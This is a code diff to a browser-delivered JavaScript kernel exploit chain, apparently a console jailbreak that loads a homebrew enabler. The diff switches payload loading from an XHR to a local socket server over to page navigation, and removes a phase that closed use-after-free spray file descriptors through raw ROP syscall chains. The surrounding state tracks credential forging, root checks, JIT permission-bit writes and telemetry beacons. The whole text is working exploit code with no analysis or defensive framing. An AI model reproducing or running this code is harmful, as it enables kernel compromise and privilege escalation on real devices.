@@ -159,40 +159,20 @@ function p756HenAutoload() {
   const url = globalThis.HEN_AUTOLOAD_URL;
   if (!url || p756HenAutoloadStarted) return;
   p756HenAutoloadStarted = true;
-  const target = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(url) + '&t=' + Date.now();
-  let tries = 0;
-  function report(data) {
-    try { if (typeof send_beacon_sync === 'function') send_beacon_sync('HEN_PULL', data); } catch (e) {}
+  // An XHR from this https page to http://127.0.0.1:9021 is blocked as mixed content
+  // (0 of 21 fleet attempts reached socksrv); a top-level navigation is not, so hand
+  // off like probe1410: to the http panel, or straight to socksrv if no panel is set.
+  let target = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(url) + '&t=' + Date.now();
+  let tag = 'nav=1';
+  if (globalThis.HEN_USE_PANEL && globalThis.HEN_PANEL_URL) {
+    let psid = '', pfw = '';
+    try { psid = BEACON_SID || ''; } catch (e) {}
+    try { pfw = FW_VERSION || ''; } catch (e) {}
+    target = globalThis.HEN_PANEL_URL + '?s=' + encodeURIComponent(psid) + '&fw=' + encodeURIComponent(pfw);
+    tag = 'panel=1';
   }
-  function attempt() {
-    tries++;
-    let settled = false;
-    try {
-      const xhr = new XMLHttpRequest();
-      xhr.open('GET', target, true);
-      xhr.timeout = 20000;
-      xhr.onload = function () {
-        if (settled) return; settled = true;
-        const txt = String(xhr.responseText || '');
-        report(`tries=${tries}|status=${xhr.status}|len=${txt.length}|done=${txt.indexOf('boot step: done') >= 0 ? 1 : 0}|welcome=${txt.indexOf('welcome to AniketosHEN') >= 0 ? 1 : 0}`);
-      };
-      xhr.onerror = function () {
-        if (settled) return; settled = true;
-        if (tries < 20) setTimeout(attempt, 600);
-        else report(`tries=${tries}|status=error`);
-      };
-      xhr.ontimeout = function () {
-        if (settled) return; settled = true;
-        const txt = String(xhr.responseText || '');
-        report(`tries=${tries}|status=timeout|len=${txt.length}|done=${txt.indexOf('boot step: done') >= 0 ? 1 : 0}`);
-      };
-      xhr.send();
-    } catch (e) {
-      if (tries < 20) setTimeout(attempt, 600);
-      else report(`tries=${tries}|status=exception`);
-    }
-  }
-  setTimeout(attempt, 1200);
+  try { if (typeof send_beacon_sync === 'function') send_beacon_sync('HEN_PULL', tag); } catch (e) {}
+  setTimeout(function () { try { location.href = target; } catch (e) {} }, 400);
 }
 function p756U32(bytes, off) {
   return (bytes[off] | (bytes[off + 1] << 8) | (bytes[off + 2] << 16) | (bytes[off + 3] << 24)) >>> 0;
@@ -587,11 +567,6 @@ function poc_prepare() {
   q.pageBOrig = null; q.pageBMod = null; q.origFp = 0n; q.origFp2 = 0n; q.fakeK2 = 0n; q.wrTarget = 0n; q.expWrite = 0; q.wrPair = false; q.fchmodRet = -1; q.wrGot = -1; q.writeOk = false; q.twentyTwo = false; q.cred = 0n; q.credLo = -1; q.credHi = -1; q.credOk = false; q.credRef = -1; q.credUid = -1; q.credRuid = -1; q.credSvuid = -1; q.credGid = -1; q.rootOk = false; q.seteuidRet = -1; q.uid1v = -1; q.euid1v = -1; q.setuidRet = -1; q.setgidRet = -1; q.uid2v = -1; q.euid2v = -1; q.gid2v = -1; q.egid2v = -1; q.credFchmodRet = -1; q.gidFchmodRet = -1; q.gid1v = -1; q.egid1v = -1; q.uidR = -1; q.euidR = -1; q.gidR = -1; q.egidR = -1; q.uidR2 = -1; q.euidR2 = -1; q.gidR2 = -1; q.egidR2 = -1; q.twentyTwo = false; q.wr32 = 0n; q.fchownRet = -1; q.fchownZeroRet = -1; q.w0 = -1; q.w1 = -1; q.wz0 = -1; q.wz1 = -1; q.wOk = false; q.wzOk = false; q.crossVal = -1; q.capsLo = -1; q.capsHi = -1; q.preCred = -1; q.cross67 = -1; q.fakeOps = 0n; q.fchmodAltRet = -1; q.capHiAfter = -1; q.fchmodUidRet = -1; q.fchmodCapRet = -1; q.seteuidBackRet = -1; q.uidC = -1; q.euidC = -1; q.capSet = false; q.twentyTwo = false; q.altUidRet = -1; q.svuid48Ret = -1; q.cap62Ret = -1; q.capHiSet = -1; q.origFlag = -1; q.origCnt = -1; q.flagPre = -1; q.cntPre = -1; q.fl0 = -1; q.fchownFlagRet = -1; q.flagPost = -1; q.cntPost = -1; q.fl1 = -1; q.restoreRet = -1; q.flag2 = -1; q.cnt2 = -1; q.fl2 = -1; q.restoredOk = false; q.newFoLow = -1; q.origFoLow = -1; q.origFoHigh = -1; q.foLow0 = -1; q.foHigh0 = -1; q.fchownChmodRet = -1; q.foLow1 = -1; q.foHigh1 = -1; q.fchmodGlobalRet = -1; q.scr0 = -1; q.chmodOk = false; q.restLo = -1; q.restHi = -1; q.newFilePtr = 0n; q.openNewRet = -1; q.closeQRet = -1; q.newFpOk = false; q.actCred = 0n; q.actLo = -1; q.actHi = -1; q.actOk = false; q.rdUid0 = -1; q.rdRuid0 = -1; q.setUidRet = -1; q.rdUid1 = -1; q.rdRuid1 = -1; q.uidA = -1; q.euidA = -1; q.restoreUidRet = -1; q.rdUid2 = -1; q.uidB = -1; q.euidB = -1; q.credEditOk = false; q.auth0 = 0n; q.auth1 = 0n; q.auth2 = 0n; q.auth3 = 0n; q.auth4 = 0n; q.caps0 = 0n; q.caps3 = 0n; q.caps4 = 0n; q.appBefore = -1; q.appAfter07 = -1; q.appRcmgr = -1; q.appRestored = -1; q.setAuth07Ret = -1; q.setAuthRcmgrRet = -1; q.setCapsRet = -1; q.restoreAuthRet = -1; q.restoreCapsRet = -1; q.credForgeOk = false; q.mntPath = 0; q.fstypePath = 0; q.fstypeKey = 0; q.fspathKey = 0; q.iov = 0; q.mp4Path = 0; q.devstatPath = 0; q.dmemcntPath = 0; q.decidPath = 0; q.mp4decidPath = 0; q.nmountRet = -1; q.dmemcntA = -1; q.mkdirRet = -1; q.mountRet = -1; q.mp4A = -1; q.mp4B = -1; q.devstatA = -1; q.devstatB = -1; q.decidC = -1; q.mp4decidC = -1; q.mountErrno = -1;
   q.closeEnabled = false; q.cleanupCur = 0; q.cleanupEnd = -1;
   q.cleanupStartUsed = 0; q.cleanupN = 0;
-  // Early spray drain (runs before kprep): close firstDup..lastDup except the
-  // [hitFd, hitFd+43] overlap window, so kprep's fresh pktopts sockets land in
-  // clean zones instead of ones polluted by still-open UAF-aliased spray fds.
-  q.preClEnabled = false; q.preClPart = 'A'; q.preClCur = 0; q.preClEnd = -1;
-  q.preClStartUsed = 0; q.preClN = 0;
   q.targets = []; q.kfakeVals = []; q.injN = 0; q.injOk = 0; q.injLastErr = 0;
   q.probeR = 16; q.credR = 17; q.rootR = 18; q.staticR = 19; q.postStart = 20;
   q.injStart = 16; q.growStart = 0; q.growAdded = 0; q.scan2R = 0; q.tailChunks = 24; q.basePath = 0; q.note = '';
@@ -1398,16 +1373,6 @@ function poc_run() {
         for (const fd of init) {
           if (fd >= 0 && !seen[fd] && ci < 20) { calls.push(p756S(6, [fd], 'ci' + (ci++))); seen[fd] = 1; }
         }
-      }
-    } else if (q.phase === 'precleanup') {
-      q.preClN = 0;
-      if (q.preClEnabled && q.preClCur <= q.preClEnd) {
-        const n = Math.min(P756_CLOSE_PER_ROUND, q.preClEnd - q.preClCur + 1);
-        q.preClStartUsed = q.preClCur;
-        q.preClN = n;
-        const raw = [];
-        for (let i = 0; i < n; i++) raw.push(t.pop_rax, 6, t.pop_rdi, q.preClCur + i, t.syscall_wrapper);
-        calls.push({ raw, tag: 'preClBatch' });
       }
     }
     calls.push(p756E());
@@ -2269,17 +2234,8 @@ function poc_done() {
       q.jitC1Lo = c1lo >>> 0; q.jitC1Hi = c1hi >>> 0; q.jitA80 = a80 >>> 0; q.jitA84 = a84 >>> 0; q.jitA88 = a88 >>> 0; q.jitA82raw = a82 >>> 0;
       const rds = [rv('jrC1Lo'), rv('jrC1Hi'), rv('jrA80'), rv('jrA84'), rv('jrA88'), rv('jrA82')];
       q.jitReadOk = (rds.every((x) => x === 0) && c1lo >= 0 && c1hi >= 0 && a80 >= 0 && a84 >= 0 && a88 >= 0 && a82 >= 0);
-      q.phase = q.jitReadOk ? 'precleanup' : 'verify';
-      if (q.jitReadOk) {
-        // Drain the dangling dup-spray before kprep builds fresh pktopts sockets.
-        // Close firstDup..lastDup minus the [hitFd, hitFd+43] overlap window that
-        // jit_write/kprep still read/write through; gated on the same reliable-fd
-        // check as the final cleanup so a count mismatch falls back to no-op.
-        q.preClEnabled = (q.closeEnabled && q.firstDup > 0 && q.hitFd >= q.firstDup && q.hitFd + 43 <= q.lastDup);
-        q.preClPart = 'A';
-        q.preClCur = q.firstDup;
-        q.preClEnd = q.hitFd - 1;
-      }
+      q.phase = q.jitReadOk ? 'kprep' : 'verify';
+      if (q.jitReadOk) { q.kpStep = 'setup1'; q.kpMaster = -1; q.kpVictim = -1; q.kpPipe0 = -1; q.kpPipe1 = -1; q.kpSrc = null; q.kpPipeFile = 0n; q.kpKdata = 0n; q.kpWr = []; q.kpRd = [0n, 0n, 0n, 0n]; }
       const hx = (x, n) => (x >>> 0).toString(16).padStart(n, '0');
       p756Sync('P756J1', `cred=0x${q.liveCred.toString(16)}|c1=0x${hx(c1hi, 8)}${hx(c1lo, 8)}|a80=0x${hx(a80, 8)}|a84=0x${hx(a84, 8)}|a88=0x${hx(a88, 8)}|a82=0x${hx(a82, 8)}|rd=${rds.join(',')}|ok=${q.jitReadOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
       return false;
@@ -2298,37 +2254,6 @@ function poc_done() {
       q.phase = 'jit_exec';
       const hx = (x, n) => (x >>> 0).toString(16).padStart(n, '0');
       p756Sync('P756J2', `w1=${w1}|w2=${w2}|hiBefore=0x${hx(q.jitC1Hi, 8)}|hiAfter=0x${hx(hb, 8)}|b6f=0x${hx(hiByte, 2)}|bit61=${(hiByte & 0x20) ? 1 : 0}|bit62=${(hiByte & 0x40) ? 1 : 0}|a82=0x${hx(a82b, 8)}|exec80=${(a82b & 0x80) ? 1 : 0}|bitsOk=${q.jitBitsOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
-      return false;
-    }
-    if (ph === 'precleanup') {
-      if (q.preClN > 0) q.preClCur = q.preClStartUsed + q.preClN;
-      const err = p756ReadErrno(v, q);
-      let done = false;
-      if (!q.preClEnabled) {
-        done = true;
-      } else if (q.preClCur > q.preClEnd) {
-        if (q.preClPart === 'A') {
-          // range A (firstDup..hitFd-1) drained; switch to B (hitFd+44..lastDup)
-          q.preClPart = 'B';
-          q.preClCur = q.hitFd + 44;
-          q.preClEnd = q.lastDup;
-          if (q.preClCur > q.preClEnd) done = true;
-        } else {
-          done = true;
-        }
-      }
-      if (done) {
-        if (q.preClEnabled) {
-          // Bulk spray already closed; retarget the final cleanup to only mop the
-          // preserved overlap window (infra fds still close on the last round).
-          q.cleanupCur = q.hitFd;
-          q.cleanupEnd = q.hitFd + 43;
-        }
-        q.phase = 'kprep';
-        q.kpStep = 'setup1'; q.kpMaster = -1; q.kpVictim = -1; q.kpPipe0 = -1; q.kpPipe1 = -1;
-        q.kpSrc = null; q.kpPipeFile = 0n; q.kpKdata = 0n; q.kpWr = []; q.kpRd = [0n, 0n, 0n, 0n];
-      }
-      p756Sync('P756PCL', `part=${q.preClPart}|cur=${q.preClCur}|end=${q.preClEnd}|enabled=${q.preClEnabled ? 1 : 0}|hit=${q.hitFd}|first=${q.firstDup}|last=${q.lastDup}|phase=${q.phase}|err=${err}`);
       return false;
     }
     if (ph === 'kprep') {
